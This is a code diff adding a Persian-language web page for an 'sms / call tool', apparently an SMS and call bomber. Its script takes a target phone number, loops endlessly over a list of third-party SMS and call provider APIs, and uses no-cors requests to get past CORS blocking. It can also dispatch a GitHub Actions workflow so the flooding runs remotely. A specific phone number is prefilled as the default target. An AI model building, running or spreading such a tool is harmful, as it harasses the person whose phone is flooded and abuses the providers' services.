@@ -1,0 +1,322 @@
+<!doctype html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>sms tool</title>
+<style>
+  :root { color-scheme: dark; }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0; padding: 18px; font: 15px/1.7 system-ui, -apple-system, "Segoe UI", sans-serif;
+    background: #0d1117; color: #e6edf3; max-width: 720px; margin-inline: auto;
+  }
+  h1 { font-size: 19px; margin: 0 0 14px; }
+  label { display: block; font-size: 13px; color: #8b949e; margin: 14px 0 6px; }
+  input, select {
+    width: 100%; padding: 11px 12px; border-radius: 9px; border: 1px solid #30363d;
+    background: #161b22; color: #e6edf3; font-size: 16px; font-family: inherit;
+  }
+  .row { display: flex; gap: 10px; }
+  .row > div { flex: 1; }
+  .btns { display: flex; gap: 10px; margin-top: 18px; }
+  button {
+    flex: 1; padding: 13px; border-radius: 9px; border: 0; font-size: 16px;
+    font-weight: 600; font-family: inherit; cursor: pointer;
+  }
+  #start { background: #238636; color: #fff; }
+  #start:disabled, #stop:disabled { opacity: .45; }
+  #stop { background: #da3633; color: #fff; }
+  #stop:disabled { background: #30363d; color: #8b949e; }
+  .status {
+    margin-top: 16px; padding: 12px; border-radius: 9px; background: #161b22;
+    border: 1px solid #30363d; font-size: 14px; min-height: 46px;
+  }
+  .status b { color: #3fb950; }
+  .status .bad { color: #f85149; }
+  #log {
+    margin-top: 12px; height: 220px; overflow: auto; padding: 10px; border-radius: 9px;
+    background: #010409; border: 1px solid #21262d;
+    font: 12px/1.6 ui-monospace, SFMono-Regular, Menlo, monospace; direction: ltr; text-align: left;
+    white-space: pre-wrap; color: #8b949e;
+  }
+  .hint { font-size: 12px; color: #6e7681; margin-top: 8px; }
+  a { color: #58a6ff; }
+</style>
+</head>
+<body>
+
+<h1>sms / call tool</h1>
+
+<label for="phone">شماره هدف</label>
+<input id="phone" inputmode="tel" placeholder="09xxxxxxxxx" value="09045074491">
+
+<label for="token">توکن گیت‌هاب (اختیاری — بدون توکن حالت مرورگری)</label>
+<input id="token" type="password" placeholder="github_pat_...">
+
+<div class="hint">
+  توکن از <a href="https://github.com/settings/tokens?type=beta" target="_blank" rel="noopener">settings/tokens</a>
+  با دسترسی <b>Actions: Read and write</b> روی همین ریپو بساز. توکن فقط در مرورگر خودت ذخیره می‌شود.
+  بدون توکن، درخواست‌ها از خود مرورگر می‌روند (بعضی سرویس‌ها CORS دارند و رد می‌شوند).
+</div>
+
+<div class="row">
+  <div>
+    <label for="mode">نوع</label>
+    <select id="mode">
+      <option value="both">پیامکی + تماس</option>
+      <option value="sms">فقط پیامکی</option>
+      <option value="call">فقط تماس</option>
+    </select>
+  </div>
+  <div>
+    <label for="repeat">تکرار هر provider</label>
+    <select id="repeat">
+      <option>1</option><option>2</option><option>3</option><option>5</option>
+    </select>
+  </div>
+</div>
+
+<div class="btns">
+  <button id="start">شروع</button>
+  <button id="stop" disabled>توقف</button>
+</div>
+
+<div class="status" id="status">آماده.</div>
+<div id="log"></div>
+
+<script>
+const OWNER = 'MrTelo', REPO = 'sms-tool', WF = 'runner.yml', BRANCH = 'main';
+
+const $ = (s) => document.querySelector(s);
+const logBox = $('#log');
+const statusBox = $('#status');
+
+let runId = null, pollTimer = null, clientRunning = false;
+let stats = { sent: 0, ok: 0, bad: 0, opaque: 0 };
+
+if (localStorage.getItem('gh_token')) $('#token').value = localStorage.getItem('gh_token');
+if (localStorage.getItem('target')) $('#phone').value = localStorage.getItem('target');
+$('#token').addEventListener('change', () => localStorage.setItem('gh_token', $('#token').value.trim()));
+$('#phone').addEventListener('change', () => localStorage.setItem('target', $('#phone').value.trim()));
+
+function log(msg) {
+  const t = new Date().toTimeString().slice(0, 8);
+  logBox.textContent += `[${t}] ${msg}\n`;
+  logBox.scrollTop = logBox.scrollHeight;
+}
+
+function say(html) { statusBox.innerHTML = html; }
+
+/* ---------- شماره ---------- */
+function parsePhone(raw) {
+  let p = (raw || '').replace(/[\s\-()]/g, '');
+  if (p.startsWith('00')) p = '+' + p.slice(2);
+  let rest;
+  if (p.startsWith('+98')) rest = p.slice(3);
+  else if (p.startsWith('98') && p.length === 12) rest = p.slice(2);
+  else if (p.startsWith('0') && p.length === 11) rest = p.slice(1);
+  else if (p.length === 10) rest = p;
+  else return null;
+  if (!/^\d{10}$/.test(rest) || !rest.startsWith('9')) return null;
+  return { cc: rest, intl: '+98' + rest, local: '0' + rest };
+}
+
+/* ---------- GitHub API ---------- */
+async function gh(path, opts = {}) {
+  const token = $('#token').value.trim();
+  const res = await fetch('https://api.github.com' + path, {
+    ...opts,
+    headers: {
+      'Accept': 'application/vnd.github+json',
+      'Authorization': 'Bearer ' + token,
+      'Content-Type': 'application/json'
+    }
+  });
+  if (!res.ok) throw new Error(`GitHub ${res.status}: ${(await res.text()).slice(0, 200)}`);
+  return res.status === 204 ? null : res.json();
+}
+
+async function latestRun() {
+  const data = await gh(`/repos/${OWNER}/${REPO}/actions/workflows/${WF}/runs?per_page=1`);
+  return data.workflow_runs[0] || null;
+}
+
+/* ---------- تمپلیت ---------- */
+const TOKENS = ['cc', 'intl', 'local'];
+
+function renderStr(s, sp, ua) {
+  return String(s)
+    .replaceAll('{cc}', sp.cc)
+    .replaceAll('{intl}', sp.intl)
+    .replaceAll('{local}', sp.local)
+    .replaceAll('{ua}', ua);
+}
+
+function renderDeep(v, sp, ua) {
+  if (typeof v === 'string') return renderStr(v, sp, ua);
+  if (Array.isArray(v)) return v.map(x => renderDeep(x, sp, ua));
+  if (v && typeof v === 'object') {
+    const out = {};
+    for (const k of Object.keys(v)) out[renderStr(k, sp, ua)] = renderDeep(v[k], sp, ua);
+    return out;
+  }
+  return v;
+}
+
+function buildRequest(api, sp) {
+  const ua = navigator.userAgent;
+  let url = String(api.url);
+  if (url.includes('?')) {
+    const i = url.indexOf('?');
+    const base = url.slice(0, i), query = url.slice(i + 1);
+    url = renderStr(base, sp, ua) + '?' + renderStr(query.replaceAll('{intl}', encodeURIComponent(sp.intl)), sp, ua);
+  } else {
+    url = renderStr(url, sp, ua);
+  }
+
+  const headers = Object.assign({
+    'Accept': 'application/json, text/plain, */*',
+    'Accept-Language': 'en-US,en;q=0.9,fa;q=0.8'
+  }, renderDeep(api.headers || {}, sp, ua));
+
+  let body;
+  let method = (api.method || 'POST').toUpperCase();
+
+  if (api.payload !== undefined) {
+    headers['Content-Type'] = 'application/json';
+    body = JSON.stringify(renderDeep(api.payload, sp, ua));
+  } else if (api.data !== undefined) {
+    const d = renderDeep(api.data, sp, ua);
+    if (typeof d === 'string') { headers['Content-Type'] = 'application/x-www-form-urlencoded'; body = d; }
+    else { headers['Content-Type'] = 'application/json'; body = JSON.stringify(d); }
+  } else if (api.params !== undefined) {
+    const q = new URLSearchParams(renderDeep(api.params, sp, ua)).toString();
+    url += (url.includes('?') ? '&' : '?') + q;
+  } else {
+    body = undefined;
+  }
+
+  return { url, method, headers, body };
+}
+
+/* ---------- حالت مرورگری (بدون توکن) ---------- */
+async function clientLoop(sp) {
+  const apis = (await (await fetch('apis.json')).json()).filter(a => a.url && a.enabled !== false);
+  const mode = $('#mode').value;
+  const list = apis.filter(a => {
+    const isCall = (a.tags || []).some(t => String(t).toLowerCase() === 'call');
+    return mode === 'both' || (mode === 'call') === isCall;
+  });
+  log(`حالت مرورگری: ${list.length} سرویس، بدون توکن. توجه: مرورگر اجازه تغییر User-Agent را نمی‌دهد.`);
+
+  while (clientRunning) {
+    const order = list.slice().sort(() => Math.random() - 0.5);
+    for (const api of order) {
+      if (!clientRunning) break;
+      const req = buildRequest(api, sp);
+      stats.sent++;
+      try {
+        const ctrl = new AbortController();
+        const t = setTimeout(() => ctrl.abort(), 9000);
+        const r = await fetch(req.url, { method: req.method, headers: req.headers, body: req.body, signal: ctrl.signal });
+        clearTimeout(t);
+        if (r.ok) stats.ok++; else stats.bad++;
+      } catch (e) {
+        stats.bad++;
+        try {
+          await fetch(req.url, { method: req.method, body: req.body, mode: 'no-cors' });
+          stats.opaque++;
+        } catch (_) {}
+      }
+      renderStats();
+      await new Promise(r => setTimeout(r, 120));
+    }
+  }
+}
+
+function renderStats() {
+  say(`ارسال: <b>${stats.sent}</b> · موفق: <b>${stats.ok}</b> · ناموفق: <span class="bad">${stats.bad}</span> · خاموش: ${stats.opaque}`);
+}
+
+/* ---------- شروع / توقف ---------- */
+$('#start').addEventListener('click', async () => {
+  const sp = parsePhone($('#phone').value);
+  if (!sp) { say('<span class="bad">شماره نامعتبر است.</span>'); return; }
+
+  $('#start').disabled = true;
+  $('#stop').disabled = false;
+  logBox.textContent = '';
+  stats = { sent: 0, ok: 0, bad: 0, opaque: 0 };
+
+  const token = $('#token').value.trim();
+
+  if (!token) {
+    clientRunning = true;
+    say('در حال ارسال از مرورگر…');
+    clientLoop(sp).catch(e => { log('خطا: ' + e.message); });
+    return;
+  }
+
+  try {
+    say('ارسال درخواست به GitHub Actions…');
+    await gh(`/repos/${OWNER}/${REPO}/actions/workflows/${WF}/dispatches`, {
+      method: 'POST',
+      body: JSON.stringify({
+        ref: BRANCH,
+        inputs: {
+          phone: sp.local,
+          mode: $('#mode').value,
+          repeat: $('#repeat').value,
+          cooldown: '3'
+        }
+      })
+    });
+    log('workflow_dispatch ارسال شد');
+    pollTimer = setInterval(poll, 4000);
+    setTimeout(poll, 3000);
+  } catch (e) {
+    say('<span class="bad">' + e.message + '</span>');
+    log(e.message);
+    $('#start').disabled = false;
+    $('#stop').disabled = true;
+  }
+});
+
+$('#stop').addEventListener('click', async () => {
+  clientRunning = false;
+  if (pollTimer) { clearInterval(pollTimer); pollTimer = null; }
+
+  if (runId) {
+    try {
+      await gh(`/repos/${OWNER}/${REPO}/actions/runs/${runId}/cancel`, { method: 'POST' });
+      log('cancel ارسال شد');
+    } catch (e) { log('cancel خطا: ' + e.message); }
+  }
+
+  $('#stop').disabled = true;
+  $('#start').disabled = false;
+  say('متوقف شد.');
+});
+
+async function poll() {
+  try {
+    const run = await latestRun();
+    if (!run) return;
+    runId = run.id;
+    const mins = Math.floor((Date.now() - new Date(run.created_at).getTime()) / 60000);
+    if (run.status === 'in_progress' || run.status === 'queued') {
+      say(`<b>در حال اجرا</b> — ${run.status} · ${mins} دقیقه · شماره‌ی اجرا ${run.id}`);
+    } else {
+      say(`اجرا تمام شد: <b>${run.conclusion}</b> · <a href="${run.html_url}" target="_blank" rel="noopener">لاگ</a>`);
+      clearInterval(pollTimer); pollTimer = null; runId = null;
+      $('#start').disabled = false;
+      $('#stop').disabled = true;
+    }
+  } catch (e) {
+    log('poll: ' + e.message);
+  }
+}
+</script>
+</body>
+</html>
